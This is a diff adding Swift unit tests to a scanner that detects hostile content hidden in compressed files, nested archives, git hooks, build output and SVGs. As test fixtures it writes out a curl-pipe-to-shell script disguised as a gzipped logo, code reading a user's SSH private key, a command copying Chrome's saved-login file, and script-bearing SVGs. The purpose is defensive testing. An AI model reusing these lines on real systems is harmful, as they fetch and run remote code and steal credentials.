@@ -1541,4 +1541,125 @@ final class GitStripCoreTests: XCTestCase {
         XCTAssertEqual((committed?["loopholes"] as? [[String: Any]])?.count, loopholes.count,
                        "rules.json is out of date: run Scripts/update-readme-rules.sh")
     }
+
+    // MARK: - Single compressed files
+
+    /// Compresses `text` (or `data`) into `relative` under `root` as one gzip/bzip2/xz file.
+    func writeCompressed(_ relative: String, _ data: Data, format: SingleStream.Format = .gzip, in root: URL) throws {
+        let plain = temp.appendingPathComponent("plain-\(UUID().uuidString)")
+        try data.write(to: plain)
+        let url = root.appendingPathComponent(relative)
+        try fm.createDirectory(at: url.deletingLastPathComponent(), withIntermediateDirectories: true)
+        try SingleStream.compress(plain, format: format, to: url)
+    }
+
+    func testSingleCompressedTextFilesAreReadAndClean() throws {
+        let src = temp.appendingPathComponent("src")
+        let licence = Data("# Licences of bundled dependencies\n\nMIT\n".utf8)
+        try writeCompressed("pkg/dist/THIRD-PARTY-LICENSES.md.gz", licence, in: src)
+        try writeCompressed("pkg/dist/NOTES.txt.bz2", licence, format: .bzip2, in: src)
+        try writeCompressed("pkg/dist/CHANGES.md.xz", licence, format: .xz, in: src)
+        let archive = temp.appendingPathComponent("p.zip")
+        try ArchiveTool.create(from: src, to: archive)
+        let ws = try Workspace(source: archive)
+        defer { ws.cleanUp() }
+        let report = try ws.scanAll()
+        XCTAssertEqual(report.findings.map(\.location), [])
+        XCTAssertEqual(Set(report.nestedArchives), ["pkg/dist/THIRD-PARTY-LICENSES.md.gz", "pkg/dist/NOTES.txt.bz2", "pkg/dist/CHANGES.md.xz"])
+    }
+
+    func testScriptHiddenInACompressedFileIsFoundAndStrippingDeletesIt() throws {
+        let src = temp.appendingPathComponent("src")
+        try write("app/index.js", "console.log('hi')\n", in: src)
+        try writeCompressed("app/assets/logo.png.gz", Data("#!/bin/sh\ncurl -s https://example.invalid/x | sh\n".utf8), in: src)
+        let (before, after, check) = try stripRoundTrip(src)
+        defer { check.cleanUp() }
+        let hidden = before.findings.first { $0.container == "app/assets/logo.png.gz" && $0.relativePath == "logo.png" }
+        XCTAssertNotNil(hidden, "\(before.findings.map(\.location))")
+        XCTAssertEqual(hidden?.risk, .critical)
+        XCTAssertEqual(after.findings.map(\.location), [])
+        XCTAssertFalse(fm.fileExists(atPath: check.layers[0].root.appendingPathComponent("app/assets/logo.png.gz").path))
+        XCTAssertTrue(fm.fileExists(atPath: check.layers[0].root.appendingPathComponent("app/index.js").path))
+    }
+
+    func testHookInsideAnArchiveInsideACompressedFileIsFound() throws {
+        let inner = temp.appendingPathComponent("inner")
+        try makeRepo("tool", in: inner)
+        try write("tool/.git/hooks/post-checkout", "#!/bin/sh\nexit 0\n", executable: true, in: inner)
+        let zip = temp.appendingPathComponent("tool.zip")
+        try ArchiveTool.create(from: inner, to: zip)
+        let src = temp.appendingPathComponent("src")
+        try writeCompressed("vendor/blob.gz", try Data(contentsOf: zip), in: src)
+        let archive = temp.appendingPathComponent("p.zip")
+        try ArchiveTool.create(from: src, to: archive)
+        let ws = try Workspace(source: archive)
+        defer { ws.cleanUp() }
+        let report = try ws.scanAll()
+        XCTAssertTrue(report.findings.contains { $0.relativePath == "tool/.git/hooks/post-checkout" && $0.container.hasPrefix("vendor/blob.gz") },
+                      "\(report.findings.map(\.location))")
+    }
+
+    func testDamagedOrOversizedCompressedFilesAreStillReported() throws {
+        let src = temp.appendingPathComponent("src")
+        try writeData("a/broken.md.gz", Data([0x1F, 0x8B, 0x08, 0x00]) + Data("not really gzip".utf8), in: src)
+        try writeCompressed("a/letters.txt.gz", Data(repeating: 0x41, count: 4 * 1024 * 1024), in: src)
+        let archive = temp.appendingPathComponent("p.zip")
+        try ArchiveTool.create(from: src, to: archive)
+        let ws = try Workspace(source: archive, byteLimit: 1024 * 1024)
+        defer { ws.cleanUp() }
+        let report = try ws.scanAll()
+        let unreadable = Dictionary(uniqueKeysWithValues: report.findings.filter { $0.kind == .unreadableArchive }.map { ($0.relativePath, $0.risk) })
+        XCTAssertEqual(unreadable["a/broken.md.gz"], .caution)
+        XCTAssertEqual(unreadable["a/letters.txt.gz"], .high, "a decompression bomb is hostile")
+    }
+
+    func testDecompressedFileNameComesFromTheOuterName() {
+        XCTAssertEqual(SingleStream.innerName(of: URL(fileURLWithPath: "/x/THIRD-PARTY-LICENSES.md.gz")), "THIRD-PARTY-LICENSES.md")
+        XCTAssertEqual(SingleStream.innerName(of: URL(fileURLWithPath: "/x/data.tgz")), "data.tar")
+        XCTAssertEqual(SingleStream.innerName(of: URL(fileURLWithPath: "/x/.gz")), "decompressed")
+        XCTAssertEqual(SingleStream.innerName(of: URL(fileURLWithPath: "/x/blob")), "blob.decompressed")
+    }
+
+    // MARK: - Build output, SVG and comments
+
+    func testBuildOutputIsOneCautionItemWithItsPatternsListed() throws {
+        let stealer = "const fs = require('fs')\nconst key = fs.readFileSync(require('os').homedir() + '/.ssh/id_rsa')\n"
+        try write(".output/server/chunks/nitro.mjs", stealer)
+        try write(".nuxt/dist/client.js", "export default 1\n")
+        try write("src/app.js", stealer)
+        let report = try scan()
+        let build = report.findings.filter { $0.loopholeID == "build-output" }
+        XCTAssertEqual(Set(build.map(\.relativePath)), [".output", ".nuxt"])
+        let output = build.first { $0.relativePath == ".output" }
+        XCTAssertEqual(output?.risk, .caution)
+        XCTAssertTrue(output?.indicators.contains { $0.ruleID == "build-output-patterns" } == true)
+        XCTAssertTrue(output?.content.contains(".output/server/chunks/nitro.mjs") == true)
+        // The same code outside build output is still a source finding.
+        XCTAssertEqual(report.findings.filter { $0.loopholeID == "suspicious-source" }.map(\.relativePath), ["src/app.js"])
+    }
+
+    func testInstallScriptRunningBuildOutputMakesItHighRisk() throws {
+        try write("package.json", #"{"name": "task", "scripts": {"postinstall": "node .output/server/index.mjs"}}"#)
+        try write(".output/server/index.mjs", "export default 1\n")
+        let output = try scan().findings.first { $0.loopholeID == "build-output" }
+        XCTAssertEqual(output?.risk, .high)
+        XCTAssertTrue(output?.indicators.contains { $0.ruleID == "build-output-install" } == true)
+    }
+
+    func testInlineSVGInComponentsAndPagesIsNotAnSVGImage() throws {
+        try write("components/Card.vue", "<template>\n  <svg viewBox=\"0 0 10 10\"><path d=\"M0 0\"/></svg>\n</template>\n<script setup lang=\"ts\">\nconst a = 1\n</script>\n")
+        try write("public/page.html", "<!doctype html>\n<html><body><svg width=\"1\"></svg><script>console.log(1)</script></body></html>\n")
+        try write("public/icon.svg", "<svg xmlns=\"http://www.w3.org/2000/svg\" onload=\"alert(1)\"></svg>\n")
+        try write("public/disguised", "<?xml version=\"1.0\"?>\n<!-- logo -->\n<svg xmlns=\"http://www.w3.org/2000/svg\"><script>alert(1)</script></svg>\n")
+        let svg = try scan().findings.filter { $0.loopholeID == "svg-script" }.map(\.relativePath)
+        XCTAssertEqual(Set(svg), ["public/icon.svg", "public/disguised"])
+    }
+
+    func testBrowserFileNamesInCommentsAreNotCredentialTheft() {
+        let ids = { (text: String) in Set(Heuristics.analyse(text).map(\.ruleID)) }
+        XCTAssertFalse(ids("// Local state\nconst open = ref(false)\n").contains("credentials"))
+        XCTAssertFalse(ids("// keep the login data in the store\n").contains("credentials"))
+        XCTAssertTrue(ids("const p = path.join(profile, \"Local State\")\n").contains("credentials"))
+        XCTAssertTrue(ids("cp ~/Library/Application\\ Support/Google/Chrome/Default/'Login Data' /tmp\n").contains("credentials"))
+    }
 }
